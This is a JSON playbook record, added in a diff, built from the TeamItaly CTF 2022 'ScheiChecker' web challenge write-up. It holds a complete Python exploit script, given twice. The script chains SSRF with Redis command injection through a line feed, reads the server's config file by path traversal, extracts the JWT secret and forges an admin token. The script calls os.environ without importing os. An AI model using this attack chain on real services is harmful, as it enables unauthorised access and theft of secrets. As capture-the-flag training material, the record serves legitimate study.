@@ -1,0 +1,135 @@
+{
+  "id": "teamitaly-teamitalyctf-2022-3f28ff0c043c",
+  "technique_id": "TECH-01D432E4FA8C3E8E",
+  "name": "TeamItaly CTF 2022",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "ssrf",
+  "platform": "TeamItalyCTF 2022",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "https",
+    "redis"
+  ],
+  "technologies": [
+    "Python",
+    "Redis"
+  ],
+  "description": "The challenge is a webapp which lets you display updated Italian Lira ERC20 Token prices. Source code is available for download, and necessary to solve the challenge. Flag is in the admin control panel.",
+  "concept": "The challenge is a webapp which lets you display updated Italian Lira ERC20 Token prices. Source code is available for download, and necessary to solve the challenge. Flag is in the admin control panel.",
+  "objective": "Reproduce the documented solution for TeamItaly CTF 2022 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Exploit"
+  ],
+  "flag_method": {
+    "method": "The write-up states: Flag is in the admin control panel",
+    "location": "solution text",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "TeamItaly/TeamItalyCTF-2022",
+    "url": "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/ScheiChecker/README.md",
+    "author": "TeamItaly",
+    "license": "not stated",
+    "path": "ScheiChecker/README.md",
+    "commit": "56f6d1c2a951132080269782c451692150518d44",
+    "retrieved_at": "2026-11-26T15:56:39.714898+00:00",
+    "content_sha256": "e1001999a9524ea5e3bdcb5c99b96e5de52a40d7091493e15a4f38dfa4a1c097",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "15310d47e7fb886bae84f3aede314d6414eaf41e7c9f42de01c6aa5884798b5f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/ScheiChecker/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/TeamItaly/TeamItalyCTF-2022/blob/56f6d1c2a951132080269782c451692150518d44/ScheiChecker/README.md"
+  ],
+  "source_repository": "TeamItaly/TeamItalyCTF-2022",
+  "author": "TeamItaly",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T15:56:39.714931+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "TeamItaly CTF 2022",
+      "ssrf",
+      "TeamItalyCTF 2022"
+    ],
+    "services": [
+      "http",
+      "https",
+      "redis"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "Requires PyJWT, secrets, and requests.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import re\nimport jwt\nimport sys\nimport json\nimport secrets\nimport hashlib\nimport requests\n\nfrom urllib.parse import quote\n\n# Retrieve flag from the remote service\nchallenge_url = os.environ.get(\n    \"URL\", \"http://schei-checker.challs.teamitaly.eu:15001\")\nredis_url = 'schei-redis:6379'\n\n# Generate a random IP (doesn't need to be a valid one)\nrandom_ip = secrets.token_hex(12)\nrandom_ip_hash  = hashlib.sha256(random_ip.encode()).hexdigest()\nprint(\"[*] Random IP: %s\" % random_ip)\nprint(\"[*] Random IP hash: %s\" % random_ip_hash)\n\n# Create a JSON string with the IP registered as banned,\n# and the ban page changed to the server config file\njson = '\"' + json.dumps({\n    \"ip\": random_ip,\n    \"banPage\": \"../config.js\",\n    \"attempts\": 40\n}).replace('\"', '\\\\\"') + '\"'\n\n# Use the HTTP Authentication trick to connect to Redis instead of the challenge server,\n# and use the query string line feed injection to register the JSON payload into redis\nredis_attack = \"set auth#%s %s\\n\" % (random_ip_hash, json)\nurl_attack = (\n    \"@\" + redis_url + \"/?\"+\n    \"\\n\" +\n    redis_attack +\n    \"\\n\"\n)\nurl = challenge_url+'/pricesAPI/getPrice?url=' + quote(url_attack)\nprint(\"[*] Attack URL: %s\" % url_attack)\nprint(\"[*] Final URL: %s\" % url)\nprint(\"[*] Redis attack: %s\" % redis_attack)\n\nresponse = requests.get(url).text\nprint(\"[*] Response: %s\" % response)\n\n# Make a login request to retrieve the ban page (which is now the config file)\nconfig = requests.post(challenge_url+'/adminAPI/login?', json={\n    \"username\": \"admin\",\n    \"password\": random_ip_hash[:10]\n}, headers={'X-Forwarded-For': random_ip}).text\nprint(\"[*] Configuration file:\\n    %s\" % config.replace(\"\\r\\n\", \"\\n\").replace(\"\\n\", \"\\n    \"))\n\n# Parse the JWT secret from the configuration file\njwt_secret = re.search(r'jwtSecret[ ]*=[ ]*[\\`\\\"\\'](.*)[\\`\\\"\\']', config)\njwt_secret = jwt_secret.group(1)\nprint(\"[*] JWT secret: %s\" % jwt_secret)\n\n# Craft admin JWT token\nadmin_token = jwt.encode({'username': 'admin'}, jwt_secret, algorithm='HS256')\nprint(\"[*] Admin JWT token: %s\" % admin_token)\n\n# Request the flag from the admin panel\nflag = requests.get(challenge_url+'/adminAPI/getCTFFlag', headers={'Authorization': 'Bearer ' + admin_token}).json()\nprint(\"[*] Flag: %s\" % flag)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "exploit",
+      "phase": "exploitation",
+      "title": "Exploit",
+      "action": "Requires PyJWT, secrets, and requests.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import re\nimport jwt\nimport sys\nimport json\nimport secrets\nimport hashlib\nimport requests\n\nfrom urllib.parse import quote\n\n# Retrieve flag from the remote service\nchallenge_url = os.environ.get(\n    \"URL\", \"http://schei-checker.challs.teamitaly.eu:15001\")\nredis_url = 'schei-redis:6379'\n\n# Generate a random IP (doesn't need to be a valid one)\nrandom_ip = secrets.token_hex(12)\nrandom_ip_hash  = hashlib.sha256(random_ip.encode()).hexdigest()\nprint(\"[*] Random IP: %s\" % random_ip)\nprint(\"[*] Random IP hash: %s\" % random_ip_hash)\n\n# Create a JSON string with the IP registered as banned,\n# and the ban page changed to the server config file\njson = '\"' + json.dumps({\n    \"ip\": random_ip,\n    \"banPage\": \"../config.js\",\n    \"attempts\": 40\n}).replace('\"', '\\\\\"') + '\"'\n\n# Use the HTTP Authentication trick to connect to Redis instead of the challenge server,\n# and use the query string line feed injection to register the JSON payload into redis\nredis_attack = \"set auth#%s %s\\n\" % (random_ip_hash, json)\nurl_attack = (\n    \"@\" + redis_url + \"/?\"+\n    \"\\n\" +\n    redis_attack +\n    \"\\n\"\n)\nurl = challenge_url+'/pricesAPI/getPrice?url=' + quote(url_attack)\nprint(\"[*] Attack URL: %s\" % url_attack)\nprint(\"[*] Final URL: %s\" % url)\nprint(\"[*] Redis attack: %s\" % redis_attack)\n\nresponse = requests.get(url).text\nprint(\"[*] Response: %s\" % response)\n\n# Make a login request to retrieve the ban page (which is now the config file)\nconfig = requests.post(challenge_url+'/adminAPI/login?', json={\n    \"username\": \"admin\",\n    \"password\": random_ip_hash[:10]\n}, headers={'X-Forwarded-For': random_ip}).text\nprint(\"[*] Configuration file:\\n    %s\" % config.replace(\"\\r\\n\", \"\\n\").replace(\"\\n\", \"\\n    \"))\n\n# Parse the JWT secret from the configuration file\njwt_secret = re.search(r'jwtSecret[ ]*=[ ]*[\\`\\\"\\'](.*)[\\`\\\"\\']', config)\njwt_secret = jwt_secret.group(1)\nprint(\"[*] JWT secret: %s\" % jwt_secret)\n\n# Craft admin JWT token\nadmin_token = jwt.encode({'username': 'admin'}, jwt_secret, algorithm='HS256')\nprint(\"[*] Admin JWT token: %s\" % admin_token)\n\n# Request the flag from the admin panel\nflag = requests.get(challenge_url+'/adminAPI/getCTFFlag', headers={'Authorization': 'Bearer ' + admin_token}).json()\nprint(\"[*] Flag: %s\" % flag)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "strings",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T15:56:40.332566+00:00",
+  "updated_at": "2026-11-26T15:56:40.332579+00:00"
+}
